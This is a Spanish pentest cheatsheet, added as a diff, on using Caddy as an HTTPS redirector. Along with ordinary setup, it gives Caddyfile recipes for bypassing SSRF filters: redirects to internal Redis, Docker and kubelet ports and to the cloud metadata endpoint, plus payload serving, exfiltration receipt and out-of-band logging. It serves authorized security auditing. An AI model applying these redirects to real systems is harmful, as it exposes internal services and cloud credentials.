@@ -1,0 +1,195 @@
+================================================================================
+CADDY - CHEATSHEET
+Autor: D1n0
+================================================================================
+
+--- ¿QUÉ ES Y PARA QUÉ SIRVE EN PENTEST ---
+
+# Servidor web / reverse proxy con HTTPS automático (Let's Encrypt) por defecto.
+# En auditoría interesa sobre todo como REDIRECTOR:
+#   - Recibe la petición del objetivo (HTTPS, dominio propio, pasa filtros)
+#   - La reenvía/redirige a donde nos interese (HTTP, IP interna, otro puerto)
+# Útil para: bypass de filtros SSRF basados en el valor inicial de la URL,
+# listeners OOB (out-of-band), servir payloads, downgrade HTTPS->HTTP.
+
+
+--- INSTALACIÓN ---
+
+# Debian/Ubuntu (repo oficial)
+sudo apt install -y debian-keyring debian-archive-keyring apt-transport-https
+curl -1sLf 'https://dl.cloudsmith.io/public/caddy/stable/gpg.key' | sudo gpg --dearmor -o /usr/share/keyrings/caddy-stable-archive-keyring.gpg
+curl -1sLf 'https://dl.cloudsmith.io/public/caddy/stable/debian.deb.txt' | sudo tee /etc/apt/sources.list.d/caddy-stable.list
+sudo apt update && sudo apt install caddy
+
+# Binario suelto (sin instalar como servicio)
+# Descargar desde https://caddyserver.com/download y dar permisos de ejecución
+
+
+--- ESTRUCTURA BÁSICA DEL Caddyfile ---
+
+# Un "site block" por dominio/dirección que escucha Caddy
+[DOMINIO-O-IP:PUERTO] {
+    [DIRECTIVA] [ARGUMENTOS]
+}
+
+# Ejemplo mínimo: servir un directorio
+midominio.com {
+    root * /var/www/html
+    file_server
+}
+
+
+--- ARRANQUE / GESTIÓN ---
+
+# Ejecutar en foreground (ver logs en vivo, útil en pentest)
+caddy run --config /ruta/Caddyfile
+
+# Validar sintaxis antes de lanzar
+caddy validate --config /ruta/Caddyfile
+
+# Formatear/limpiar el Caddyfile
+caddy fmt --overwrite /ruta/Caddyfile
+
+# Como servicio systemd (tras apt install)
+sudo systemctl start caddy
+sudo systemctl reload caddy   # recarga config sin cortar conexiones
+sudo systemctl stop caddy
+
+# Flags útiles de "caddy run":
+#   --config   = ruta al Caddyfile
+#   --watch    = recarga automática si cambia el fichero
+#   --adapter  = si el config no es Caddyfile (ej. json, nginx)
+
+
+--- HTTPS AUTOMÁTICO ---
+
+# Por defecto, si el bloque usa un dominio real (no IP), Caddy pide
+# certificado a Let's Encrypt automáticamente al primer arranque.
+midominio.com {
+    reverse_proxy localhost:8080
+}
+
+# Forzar HTTP en vez de HTTPS (sin TLS)
+http://midominio.com {
+    respond "sin cifrar"
+}
+
+# TLS con certificado propio / self-signed (útil en lab interno)
+midominio.com {
+    tls /ruta/cert.pem /ruta/key.pem
+}
+
+# TLS interno self-signed generado por el propio Caddy (sin CA pública)
+midominio.com {
+    tls internal
+}
+
+
+--- REVERSE PROXY ---
+
+# Reenviar todo el tráfico a otro servicio (mismo host u otro)
+midominio.com {
+    reverse_proxy 127.0.0.1:8080
+}
+
+# Reenviar a un host/puerto INTERNO de otra red (si Caddy tiene ruta a él)
+midominio.com {
+    reverse_proxy 10.10.10.5:6379
+}
+
+# Reverse proxy con path específico
+midominio.com {
+    reverse_proxy /interno/* 127.0.0.1:9000
+}
+
+
+--- REDIRECTS (301/302) — clave para bypass de filtros SSRF ---
+
+# Redirect simple: el objetivo pide midominio.com y Caddy responde
+# 301/302 apuntando a una IP/puerto interno. Si la app que audita
+# hace fetch() y SIGUE redirects sin re-validar el destino, esto
+# bypassea un filtro que solo comprueba el valor INICIAL del parámetro.
+
+midominio.com {
+    redir http://127.0.0.1:6379 301
+}
+
+# Redirect según el path pedido, para probar varios puertos con
+# el mismo dominio (evita crear un site block por puerto)
+midominio.com {
+    redir /redis  http://TARGET-INTERNO:6379 302
+    redir /docker http://TARGET-INTERNO:2375 302
+    redir /k8s    http://TARGET-INTERNO:10250 302
+    redir /meta   http://169.254.169.254/latest/meta-data/ 302
+}
+
+# Diferencia 301 vs 302: 301 (permanente) puede quedar cacheado por
+# el cliente HTTP del backend; para pruebas repetidas usar 302.
+
+
+--- SERVIR FICHEROS (payloads, exfil de datos) ---
+
+midominio.com {
+    root * /ruta/a/servir
+    file_server browse   # "browse" = listado de directorio tipo index
+}
+
+# Recibir datos exfiltrados vía PUT/POST y guardarlos a disco
+midominio.com {
+    root * /ruta/donde/guardar
+    file_server
+    # (para aceptar uploads reales hace falta un handler adicional,
+    #  ej. un módulo de terceros o un script detrás en reverse_proxy)
+}
+
+
+--- LOGGING (confirmar que la petición SSRF llegó) ---
+
+midominio.com {
+    log {
+        output file /var/log/caddy/acceso.log
+        format json
+    }
+    respond "ok" 200
+}
+
+# Ver en vivo qué está llegando (con caddy run en foreground ya se ve
+# en stdout; si corre como servicio):
+sudo journalctl -u caddy -f
+
+# En el log/journal se ve: IP origen, User-Agent, headers, timestamp
+# -> sirve para confirmar interacción "out-of-band" igual que Burp
+#    Collaborator, pero con más control sobre la respuesta.
+
+
+--- COMBO TÍPICO EN AUDITORÍA (SSRF) ---
+
+# 1. Site block con dominio propio + HTTPS automático (pasa cualquier
+#    filtro que solo acepte "https://" o dominios "normales").
+# 2. redir hacia el recurso interno objetivo (IP/puerto que el filtro
+#    bloquearía si se pusiera directo en el parámetro vulnerable).
+# 3. log activado para tener evidencia (timestamp, IP origen real del
+#    servidor vulnerable) para el informe.
+# 4. Repetir el redir cambiando destino para ir probando puertos/rutas
+#    internas ya priorizadas (metadata cloud, paneles admin, DBs...).
+
+ejemplo.com {
+    redir http://OBJETIVO-INTERNO:PUERTO 302
+    log {
+        output file /var/log/caddy/ssrf-evidencia.log
+        format json
+    }
+}
+
+
+--- NOTAS ---
+
+# El Caddyfile se recarga con "reload" sin cortar conexiones activas,
+# muy útil para ir cambiando el destino del redir puerto a puerto
+# sin tener que relanzar el proceso entero.
+#
+# Si el objetivo exige TLS válido (no self-signed) para seguir el
+# redirect, el HTTPS automático de Caddy contra un dominio real
+# resuelve eso sin esfuerzo adicional.
+
+================================================================================
